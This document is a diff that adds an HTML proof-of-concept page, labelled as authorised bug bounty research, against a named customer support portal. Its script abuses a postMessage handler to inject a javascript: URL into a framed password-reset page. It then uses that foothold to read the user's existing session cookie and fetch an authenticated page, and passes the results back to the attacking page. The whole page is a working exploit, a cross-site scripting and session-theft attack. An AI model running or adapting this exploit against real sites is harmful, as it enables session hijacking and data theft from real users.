@@ -1,0 +1,69 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="robots" content="noindex, nofollow">
+<title>Security test page 2 (authorised bug bounty research)</title>
+<style>body{font:15px sans-serif;margin:12px}pre{font-size:15px;border:1px solid #888;padding:8px;min-height:230px;white-space:pre-wrap;word-break:break-all}button{font-size:18px}</style>
+<h3>Security test: one click reads a session that was already open on another site</h3>
+<p>For a made-up test login only. Nothing is stored or sent to a server. Values are only shown here.</p>
+<p><button id="b">Continue</button> Status: <b id="s">loading frame</b></p>
+<pre id="o"></pre>
+<iframe id="f" width="700" height="260"></iframe>
+<script>
+// add #noalert to skip the alert(document.domain) at the start
+var T = 'https://customersupport.earlywarning.com';
+var f = document.getElementById('f'), s = document.getElementById('s'), o = document.getElementById('o'), ready = false;
+function run(js) {
+  f.contentWindow.postMessage(JSON.stringify({
+    requestName: 'removeAppPane',
+    params: JSON.stringify(['javascript:' + js + '//'])
+  }), '*');
+}
+f.onload = function () {
+  f.onload = null;
+  setTimeout(function () {
+    ready = true; s.textContent = 'frame ready';
+    if (location.hash !== '#noalert') { run('alert(document.domain)'); }
+  }, 1500);
+};
+f.src = T + '/passwordreset/accounts/authVerify?operation=reset&isGina=false';
+// inner() runs inside the framed page, so in the origin of the support portal
+function inner() {
+  var w = window.open('', 'ewsess');
+  var r = { from: location.origin };
+  function send() { parent.postMessage(JSON.stringify(r), '*'); w.close(); }
+  try {
+    r.page = w.location.href;
+    r.cookie = w.document.cookie;
+    w.fetch('/my.policy', { credentials: 'include' }).then(function (x) {
+      r.status = x.status; r.url = x.url; return x.text();
+    }).then(function (t) {
+      var d = new DOMParser().parseFromString(t, 'text/html');
+      d.querySelectorAll('script,style').forEach(function (e) { e.remove(); });
+      r.text = d.body.textContent.replace(/\s+/g, ' ').trim().slice(0, 260);
+      r.after = w.document.cookie;
+      send();
+    }).catch(function (e) { r.error = String(e); send(); });
+  } catch (e) { r.error = String(e); send(); }
+}
+document.getElementById('b').onclick = function () {
+  if (!ready) { s.textContent = 'wait for the frame'; return; }
+  // /passwordreset is not behind the portal login, so opening it does not start a new session
+  window.open(T + '/passwordreset/js/form-util.js', 'ewsess', 'width=300,height=200');
+  s.textContent = 'reading';
+  setTimeout(function () {
+    run('void (' + inner.toString().replace(/\s*\n\s*/g, ' ') + ')()');
+  }, 2500);
+};
+window.addEventListener('message', function (e) {
+  if (e.origin !== T) { return; }
+  var d; try { d = JSON.parse(e.data); } catch (x) { return; }
+  if (!d.from) { return; }
+  s.textContent = 'done';
+  o.textContent = 'message origin: ' + e.origin +
+    '\nhelper window: ' + d.page +
+    '\n\nsession cookie that was already there: ' + d.cookie +
+    '\n\nread with that session: GET ' + d.url + ' gives ' + d.status +
+    '\n' + d.text +
+    '\n\ncookie afterwards: ' + d.after + (d.error ? '\nerror: ' + d.error : '');
+});
+</script>
